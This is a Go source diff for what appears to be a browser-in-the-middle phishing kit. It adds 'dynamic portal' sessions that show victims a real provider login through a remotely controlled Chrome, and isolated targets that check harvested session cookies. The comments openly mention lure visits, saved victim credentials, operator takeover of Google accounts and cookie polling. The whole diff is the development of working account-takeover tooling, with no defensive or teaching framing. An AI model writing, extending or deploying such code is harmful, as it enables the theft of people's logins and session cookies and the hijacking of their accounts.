@@ -293,10 +293,13 @@ func (m *BitmManager) servePoll(w http.ResponseWriter, r *http.Request, pl *Phis
 		return
 	}
 	bs := m.get(tok)
-	if bs != nil && (bs.pl == nil || pl == nil || bs.pl.Name != pl.Name) {
+	if bs != nil && !bs.dynamic && (bs.pl == nil || pl == nil || bs.pl.Name != pl.Name) {
 		bs = nil
 	}
-	if bs == nil || (bs.page == nil && time.Since(bs.created) > 10*time.Second) {
+	if bs == nil && pl == nil {
+		bs = m.getDynamic(tok)
+	}
+	if bs == nil || (bs.page == nil && time.Since(bs.created) > 10*time.Second && !(bs.dynamic && time.Since(bs.created) < 30*time.Second)) {
 		if bs != nil {
 			m.remove(tok)
 			bs.close()
@@ -537,19 +540,34 @@ func (m *BitmManager) serveWS(w http.ResponseWriter, r *http.Request, pl *Phishl
 		// The browser manager is shared by every phishlet, so a token from
 		// another phishlet's host would resume that session and show the wrong
 		// provider (a copied URL, an inherited token).
-		if bs != nil && (bs.pl == nil || pl == nil || bs.pl.Name != pl.Name) {
+		if bs != nil && !bs.dynamic && (bs.pl == nil || pl == nil || bs.pl.Name != pl.Name) {
 			bs = nil
 		}
 		// A resumed session whose browser never came up (killed slot, server
 		// restart) would hang on about:blank forever; start a fresh one instead.
 		if bs != nil && bs.page == nil && time.Since(bs.created) > 10*time.Second {
-			m.remove(tok)
-			bs.close()
-			bs = nil
+			if bs.dynamic && time.Since(bs.created) < 30*time.Second {
+				// browser may still be launching for a dynamic portal session
+			} else {
+				m.remove(tok)
+				bs.close()
+				bs = nil
+			}
+		}
+		if bs == nil && pl == nil {
+			bs = m.getDynamic(tok)
 		}
 	}
 	log.Debug("bitm ws: resume=%v", bs != nil)
 	if bs == nil {
+		if pl == nil {
+			// Dynamic portal sessions are created before the viewer connects and
+			// are addressed only by their unguessable token.
+			w.Header().Set("Content-Type", "application/json")
+			w.WriteHeader(http.StatusServiceUnavailable)
+			_, _ = w.Write([]byte(`{"t":"busy"}`))
+			return
+		}
 		var err error
 		bs, err = m.create(r, pl)
 		if err != nil {
@@ -879,14 +897,24 @@ type BitmSession struct {
 	pending  map[int64]chan json.RawMessage
 	pendMu   sync.Mutex
 
-	cmd         *exec.Cmd
-	userDataDir string
-	takeover    bool
-	restored    bool
-	restoreUser string
-	restorePass string
-	restoreURL  string
-	startQuery  string
+	cmd          *exec.Cmd
+	userDataDir  string
+	takeover     bool
+	restored     bool
+	restoreUser  string
+	restorePass  string
+	restoreURL   string
+	startQuery   string
+	dynamic      bool
+	providerURL  string
+	providerHost string
+	dynamicEmail string
+	dynamicBases map[string]bool
+	verifyMu     sync.Mutex
+	verifyBusy   bool
+	lastVerify   time.Time
+	verifyTries  int
+	verifyBest   string
 
 	frameMu    sync.Mutex
 	frame      string
@@ -2546,6 +2574,41 @@ func (b *BitmSession) request(method string, params any, timeout time.Duration) 
 	}
 }
 
+// requestOnSession sends a command to a specific flat CDP target session on the
+// same browser websocket (used by isolated cookie verification contexts).
+func (b *BitmSession) requestOnSession(sessionID, method string, params any, timeout time.Duration) (json.RawMessage, error) {
+	if b.frameConn() == nil {
+		return nil, fmt.Errorf("no target")
+	}
+	id := atomic.AddInt64(&b.cmdID, 1)
+	ch := make(chan json.RawMessage, 1)
+	b.pendMu.Lock()
+	b.pending[id] = ch
+	b.pendMu.Unlock()
+	defer func() {
+		b.pendMu.Lock()
+		delete(b.pending, id)
+		b.pendMu.Unlock()
+	}()
+	m := map[string]any{"id": id, "method": method, "sessionId": sessionID}
+	if params != nil {
+		m["params"] = params
+	}
+	b.wmu.Lock()
+	if b.page != nil {
+		_ = b.page.WriteJSON(m)
+	}
+	b.wmu.Unlock()
+	select {
+	case raw := <-ch:
+		return raw, nil
+	case <-time.After(timeout):
+		return nil, fmt.Errorf("timeout")
+	case <-b.done:
+		return nil, fmt.Errorf("closed")
+	}
+}
+
 func (b *BitmSession) eval(expr string) string {
 	raw, err := b.request("Runtime.evaluate", map[string]any{
 		"expression": expr, "returnByValue": true,
@@ -3023,7 +3086,7 @@ func (b *BitmSession) pushSnapshot() {
 	// explicitly opt into cast. Normal Google lure visits stay on the DOM mirror
 	// as before; b.takeover is set for every google session to keep its profile
 	// resumable, so it must be paired with restored to mean "operator takeover".
-	castMode := (b.takeover && b.restored) || (b.pl != nil && b.pl.bitmCast)
+	castMode := b.dynamic || (b.takeover && b.restored) || (b.pl != nil && b.pl.bitmCast)
 	if castMode {
 		b.startCast()
 	}
@@ -3329,7 +3392,7 @@ func (b *BitmSession) navigateTo(raw string) {
 // its cookies while Chrome was closed. The saved victim credentials are used
 // once; a provider 2FA prompt, when present, is left for the operator.
 func (b *BitmSession) restoreLogin() {
-	if !b.restored {
+	if !b.restored || b.dynamic {
 		return
 	}
 	for i := 0; i < 12; i++ {
@@ -3358,6 +3421,9 @@ func (b *BitmSession) restoreLogin() {
 func (b *BitmSession) startURL() string {
 	if b.restored && b.restoreURL != "" {
 		return b.restoreURL
+	}
+	if b.providerURL != "" {
+		return b.providerURL
 	}
 	if b.restored && b.pl != nil && b.pl.Name == "google" {
 		return "https://myaccount.google.com/"
@@ -3730,11 +3796,12 @@ func (b *BitmSession) readCDP(c *websocket.Conn) {
 			return
 		}
 		var msg struct {
-			ID     int64           `json:"id"`
-			Method string          `json:"method"`
-			Params json.RawMessage `json:"params"`
-			Result json.RawMessage `json:"result"`
-			Error  json.RawMessage `json:"error"`
+			ID        int64           `json:"id"`
+			SessionID string          `json:"sessionId"`
+			Method    string          `json:"method"`
+			Params    json.RawMessage `json:"params"`
+			Result    json.RawMessage `json:"result"`
+			Error     json.RawMessage `json:"error"`
 		}
 		if json.Unmarshal(data, &msg) != nil {
 			continue
@@ -3752,6 +3819,11 @@ func (b *BitmSession) readCDP(c *websocket.Conn) {
 				default:
 				}
 			}
+			continue
+		}
+		// Events from auxiliary verification targets must not leak into the
+		// viewer's mirrored page state.
+		if msg.SessionID != "" && msg.SessionID != b.session() {
 			continue
 		}
 		switch msg.Method {
@@ -3978,6 +4050,10 @@ func (b *BitmSession) pollFields() {
 }
 
 func (b *BitmSession) pollCookies() {
+	if b.dynamic {
+		b.pollDynamicCookies()
+		return
+	}
 	b.cookieMu.Lock()
 	defer b.cookieMu.Unlock()
 	var urls []string
